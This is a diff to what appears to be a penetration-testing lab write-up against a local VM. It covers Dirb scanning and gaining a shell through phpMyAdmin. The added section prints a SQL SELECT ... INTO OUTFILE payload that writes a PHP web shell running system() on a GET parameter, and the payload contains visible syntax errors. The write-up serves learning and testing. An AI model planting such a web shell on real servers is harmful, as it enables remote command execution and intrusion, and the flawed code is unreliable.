@@ -385,7 +385,7 @@ DOWNLOADED: 276720 - FOUND: 36
 
 ## dirb cgi vulns
 
-In addition we can check for specific vulnerabilities (like cgi related) with Dirb [[xxx]](https://www.hackers-arise.com/post/2016/12/13/web-app-hacling-part-4-using-dirb-to-find-hidden-directories)
+In addition we can check for specific vulnerabilities (like cgi related) with Dirb [[xxx](https://www.hackers-arise.com/post/2016/12/13/web-app-hacling-part-4-using-dirb-to-find-hidden-directories)
 
 <details>
 <summary></summary>
@@ -509,9 +509,12 @@ Use this information to login to **192.168.56.101/phpmyadmin** with _root_ and p
 
 # Web shell SQL injection
 
-https://www.securitynewspaper.com/2020/11/30/how-to-hack-mysql-databases-pentesting-phpmyadmin/
+Check if it this one: https://nvd.nist.gov/vuln/detail/CVE-2010-3056
+
+Via the SQL Search of the DB we can inject a script that upon calling will open a web shell, that we then can use for further exploits.[[yyy](https://www.securitynewspaper.com/2020/11/30/how-to-hack-mysql-databases-pentesting-phpmyadmin/)]
 
 ![image](https://user-images.githubusercontent.com/64751701/210547452-a8070639-d91c-4615-ba26-faccffdbd078.png)
+
 ```console
 SELECT "<HTML><BODY><FORM METHOD=\"GET\" NAME=\"myform\" ACTION=\"\"><INPUT TYPE=\"text\" NAME=\"cmd\"><INPUT TYPE=\"submit\" VALUE=\"Send\"><\FORM><pre><?php if($GET['cmd']){system($_GET[\'cmd\']);} ?> <\pre><\BODY><\HTML>" INTO OUTFILE 'wshell.php'
 ```
